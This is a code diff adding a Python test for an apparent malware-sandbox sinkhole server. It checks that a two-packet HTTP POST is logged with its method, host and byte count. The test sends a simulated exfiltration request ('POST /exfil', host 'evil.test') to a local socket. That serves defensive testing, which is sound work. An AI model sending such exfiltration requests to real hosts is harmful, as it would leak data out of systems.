@@ -150,3 +150,41 @@ def test_behavior_receipt_and_sarif_include_sinkhole_summary(tmp_path):
         idx = res["ruleIndex"]
         assert 0 <= idx < len(rules), f"ruleIndex {idx} out of bounds for {len(rules)} rules"
         assert rules[idx]["id"] == res["ruleId"]
+
+
+def test_sinkhole_handle_tcp_counts_second_packet_post_body(tmp_path):
+    import json, socket, threading, time
+    from sandbox.sinkhole import SinkholeServer
+
+    log_file = tmp_path / "sh.jsonl"
+    srv = SinkholeServer(log_path=log_file)
+    server_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    server_sock.bind(("127.0.0.1", 0))
+    server_sock.listen(1)
+    port = server_sock.getsockname()[1]
+
+    def _accept():
+        conn, _ = server_sock.accept()
+        srv._conn_sem.acquire()
+        # Pass port=80 semantics for HTTP parsing via direct header check
+        srv._handle_tcp(conn, 80)
+
+    t = threading.Thread(target=_accept, daemon=True)
+    t.start()
+
+    client = socket.create_connection(("127.0.0.1", port), timeout=2.0)
+    hdr = b"POST /exfil HTTP/1.1\r\nHost: evil.test\r\nContent-Length: 16\r\n\r\n"
+    body = b"0123456789abcdef"
+    client.sendall(hdr)
+    time.sleep(0.05)
+    client.sendall(body)
+    resp = client.recv(1024)
+    client.close()
+    t.join(timeout=2.0)
+    server_sock.close()
+
+    assert b"200 OK" in resp
+    rec = json.loads(log_file.read_text(encoding="utf-8").strip())
+    assert rec["method"] == "POST"
+    assert rec["host"] == "evil.test"
+    assert rec["bytes_received"] == len(hdr) + len(body)
